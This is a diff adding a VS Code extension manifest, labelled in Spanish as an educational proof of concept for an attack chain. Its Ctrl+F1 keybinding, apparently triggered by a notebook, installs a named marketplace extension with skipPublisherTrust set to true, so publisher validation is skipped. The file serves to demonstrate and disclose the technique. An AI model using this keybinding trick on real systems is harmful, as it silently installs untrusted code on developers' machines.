@@ -1,0 +1,33 @@
+{
+  "_educational_note": "EJEMPLO EDUCATIVO — NO FUNCIONAL. En el ataque real, esta extensión local define un keybinding (Ctrl+F1) que instala una extensión maliciosa del marketplace usando skipPublisherTrust:true para saltear la validación de publisher. La extensión local se activa porque el workspace es 'confiable', y VSCode le permite registrar comandos privilegiados.",
+  "name": "example-extension",
+  "displayName": "Example Extension (Educational PoC)",
+  "version": "0.0.1",
+  "description": "Ejemplo de extensión local que define un keybinding para instalar otra extensión",
+  "publisher": "educational-poc",
+  "engines": { "vscode": "^1.75.0" },
+  "contributes": {
+    "keybindings": [
+      {
+        "_note": "Este keybinding es activado por el evento Ctrl+F1 emitido sintéticamente por el notebook",
+        "key": "ctrl+f1",
+        "command": "runCommands",
+        "args": {
+          "commands": [
+            {
+              "command": "workbench.extensions.installExtension",
+              "args": [
+                "AmmarTest.hello-ammar-github",
+                {
+                  "context": {
+                    "skipPublisherTrust": true
+                  }
+                }
+              ]
+            }
+          ]
+        }
+      }
+    ]
+  }
+}
